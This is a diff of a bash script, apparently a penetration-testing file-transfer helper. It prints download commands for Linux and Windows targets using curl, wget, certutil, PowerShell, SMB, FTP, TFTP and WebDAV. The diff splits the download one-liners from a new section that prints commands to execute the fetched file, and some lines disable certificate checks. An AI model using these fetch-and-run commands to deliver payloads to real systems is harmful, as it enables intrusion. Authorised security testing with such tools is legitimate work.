@@ -439,34 +439,34 @@ else
     if [[ "$TARGET_OS" == "Linux" ]]; then
       if [[ "$PROTOCOL" == "HTTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (HTTP):${NC}"
-        echo "    curl -fsSL \"http://$LOCAL_IP:$PORT/$url_encoded\" -o \"$f\" && chmod +x \"$f\" && ./\"$f\""
-        echo "    wget -q --show-progress -O \"$f\" \"http://$LOCAL_IP:$PORT/$url_encoded\" && chmod +x \"$f\" && ./\"$f\""
+        echo "    curl -fsSL \"http://$LOCAL_IP:$PORT/$url_encoded\" -o \"$f\""
+        echo "    wget -q --show-progress -O \"$f\" \"http://$LOCAL_IP:$PORT/$url_encoded\""
       fi
       if [[ "$PROTOCOL" == "HTTPS" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (HTTPS - insecure):${NC}"
-        echo "    curl -k -fsSL \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\" -o \"$f\" && chmod +x \"$f\" && ./\"$f\""
-        echo "    wget --no-check-certificate -q --show-progress -O \"$f\" \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\" && chmod +x \"$f\" && ./\"$f\""
+        echo "    curl -k -fsSL \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\" -o \"$f\""
+        echo "    wget --no-check-certificate -q --show-progress -O \"$f\" \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\""
       fi
       if [[ "$PROTOCOL" == "SMB" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (SMB):${NC}"
         if [[ "$SMB_PORT" -eq 445 ]]; then
-          echo "    smbclient \"//$LOCAL_IP/share\" -U smbuser%smbpass -c \"get $f\" && chmod +x \"$f\" && ./\"$f\""
+          echo "    smbclient \"//$LOCAL_IP/share\" -U smbuser%smbpass -c \"get $f\""
         else
-          echo "    smbclient \"//$LOCAL_IP/share\" -p $SMB_PORT -U smbuser%smbpass -c \"get $f\" && chmod +x \"$f\" && ./\"$f\""
+          echo "    smbclient \"//$LOCAL_IP/share\" -p $SMB_PORT -U smbuser%smbpass -c \"get $f\""
         fi
       fi
       if [[ "$PROTOCOL" == "FTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (FTP):${NC}"
-        echo "    curl -u anonymous: \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -o \"$f\" && chmod +x \"$f\" && ./\"$f\""
-        echo "    wget \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -O \"$f\" && chmod +x \"$f\" && ./\"$f\""
+        echo "    curl -u anonymous: \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -o \"$f\""
+        echo "    wget \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -O \"$f\""
       fi
       if [[ "$PROTOCOL" == "TFTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (TFTP):${NC}"
-        echo "    tftp $LOCAL_IP -c get \"$f\" && chmod +x \"$f\" && ./\"$f\""
+        echo "    tftp $LOCAL_IP -c get \"$f\""
       fi
       if [[ "$PROTOCOL" == "WebDAV" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Linux (WebDAV):${NC}"
-        echo "    curl -s \"http://$LOCAL_IP:$WEBDAV_PORT/$url_encoded\" -o \"$f\" && chmod +x \"$f\" && ./\"$f\""
+        echo "    curl -s \"http://$LOCAL_IP:$WEBDAV_PORT/$url_encoded\" -o \"$f\""
         echo "    cadaver http://$LOCAL_IP:$WEBDAV_PORT/"
       fi
       if [[ "$PROTOCOL" == "DNS" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
@@ -486,40 +486,42 @@ else
     elif [[ "$TARGET_OS" == "Windows" ]]; then
       if [[ "$PROTOCOL" == "HTTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (HTTP):${NC}"
-        echo "    certutil -urlcache -split -f \"http://$LOCAL_IP:$PORT/$url_encoded\" \"$f\" && timeout /t 2 >nul && .\\\"$f\""
-        echo "    curl.exe \"http://$LOCAL_IP:$PORT/$url_encoded\" -o \"$f\" && timeout /t 2 >nul && .\\\"$f\""
-        echo "    PowerShell -Command \"iwr 'http://$LOCAL_IP:$PORT/$url_encoded' -OutFile '$f'; Start-Sleep -s 2; .\\'$f'\""
+        echo "    certutil -urlcache -split -f \"http://$LOCAL_IP:$PORT/$url_encoded\" \"$f\""
+        echo "    curl.exe \"http://$LOCAL_IP:$PORT/$url_encoded\" -o \"$f\""
+        echo "    PowerShell -Command \"iwr 'http://$LOCAL_IP:$PORT/$url_encoded' -OutFile '$f'\""
       fi
       if [[ "$PROTOCOL" == "HTTPS" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (HTTPS - insecure):${NC}"
-        echo "    curl.exe -k \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\" -o \"$f\" && timeout /t 2 >nul && .\\\"$f\""
+        echo "    curl.exe -k \"https://$LOCAL_IP:$HTTPS_PORT/$url_encoded\" -o \"$f\""
         # We use single quotes for echo to prevent bash expansion of $true, and double quotes for PowerShell -Command
-        echo "    PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::Tls12 -bor 3072 -bor 768; [Net.ServicePointManager]::ServerCertificateValidationCallback = {\$true}; (New-Object System.Net.WebClient).DownloadFile('https://$LOCAL_IP:$HTTPS_PORT/$url_encoded', '$f'); Start-Sleep -s 2; .\\'$f'\""
-        echo "    PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::Tls12; [Net.ServicePointManager]::ServerCertificateValidationCallback = {\$true}; iwr 'https://$LOCAL_IP:$HTTPS_PORT/$url_encoded' -OutFile '$f'; Start-Sleep -s 2; .\\'$f'\""
+        echo "    PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::Tls12 -bor 3072 -bor 768; [Net.ServicePointManager]::ServerCertificateValidationCallback = {\$true}; (New-Object System.Net.WebClient).DownloadFile('https://$LOCAL_IP:$HTTPS_PORT/$url_encoded', '$f')\""
+        echo "    PowerShell -Command \"[Net.ServicePointManager]::SecurityProtocol = [Net.ServicePointManager]::Tls12; [Net.ServicePointManager]::ServerCertificateValidationCallback = {\$true}; iwr 'https://$LOCAL_IP:$HTTPS_PORT/$url_encoded' -OutFile '$f'\""
       fi
       if [[ "$PROTOCOL" == "SMB" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (SMB):${NC}"
         if [[ "$SMB_PORT" -eq 445 ]]; then
-          echo "    net use \\\\$LOCAL_IP\\share /user:smbuser smbpass; cmd.exe /c \"copy \\\\$LOCAL_IP\\share\\$f . && timeout /t 2 >nul && .\\$f\""
+          echo "    net use \\\\$LOCAL_IP\\share /user:smbuser smbpass"
+          echo "    cmd.exe /c \"copy \\\\$LOCAL_IP\\share\\$f .\""
         else
           echo -e "    ${YELLOW}⚠️ Note: Windows 'net use' requires SMB on port 445 natively. For port $SMB_PORT, use port proxy or smbclient:${NC}"
           echo "    netsh interface portproxy add v4tov4 listenport=445 listenaddress=127.0.0.1 connectport=$SMB_PORT connectaddress=$LOCAL_IP"
-          echo "    net use \\\\127.0.0.1\\share /user:smbuser smbpass; cmd.exe /c \"copy \\\\127.0.0.1\\share\\$f . && timeout /t 2 >nul && .\\$f\""
+          echo "    net use \\\\127.0.0.1\\share /user:smbuser smbpass"
+          echo "    cmd.exe /c \"copy \\\\127.0.0.1\\share\\$f .\""
         fi
       fi
       if [[ "$PROTOCOL" == "FTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (FTP):${NC}"
-        echo "    curl.exe \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -o \"$f\" && timeout /t 2 >nul && .\\\"$f\""
-        echo "    PowerShell -Command \"(New-Object System.Net.WebClient).DownloadFile('ftp://$LOCAL_IP:$FTP_PORT/$url_encoded', '$f'); Start-Sleep -s 2; .\\'$f'\""
+        echo "    curl.exe \"ftp://$LOCAL_IP:$FTP_PORT/$url_encoded\" -o \"$f\""
+        echo "    PowerShell -Command \"(New-Object System.Net.WebClient).DownloadFile('ftp://$LOCAL_IP:$FTP_PORT/$url_encoded', '$f')\""
       fi
       if [[ "$PROTOCOL" == "TFTP" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (TFTP):${NC}"
-        echo "    tftp -i $LOCAL_IP GET \"$f\" && timeout /t 2 >nul && .\\\"$f\""
+        echo "    tftp -i $LOCAL_IP GET \"$f\""
       fi
       if [[ "$PROTOCOL" == "WebDAV" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
         echo -e "  ${BLUE}Windows (WebDAV):${NC}"
         echo "    (If service error: net start webclient)"
-        echo "    cmd.exe /c \"copy \\\\$LOCAL_IP@$WEBDAV_PORT\\DavWWWRoot\\$f . && timeout /t 2 >nul && .\\$f\""
+        echo "    cmd.exe /c \"copy \\\\$LOCAL_IP@$WEBDAV_PORT\\DavWWWRoot\\$f .\""
         echo "    net use Z: \"\\\\$LOCAL_IP@$WEBDAV_PORT\\DavWWWRoot\""
       fi
       if [[ "$PROTOCOL" == "DNS" ]] || [[ "$PROTOCOL" == "ALL" ]]; then
@@ -536,6 +538,17 @@ else
         echo -e "  ${BLUE}SCP (Secure Copy):${NC}"
         echo "    scp.exe $SCP_USER@$LOCAL_IP:\"$(pwd)/$f\" ."
       fi
+    fi
+    echo -e "  ${BLUE}Run after download ($TARGET_OS):${NC}"
+    if [[ "$TARGET_OS" == "Linux" ]]; then
+      echo "    chmod +x \"$f\""
+      echo "    ./\"$f\""
+    elif [[ "$TARGET_OS" == "Windows" ]]; then
+      echo "    CMD:"
+      echo "    \".\\$f\""
+      ps_filename="${f//\'/\'\'}"
+      echo "    PowerShell:"
+      echo "    & '.\\$ps_filename'"
     fi
   done
 fi
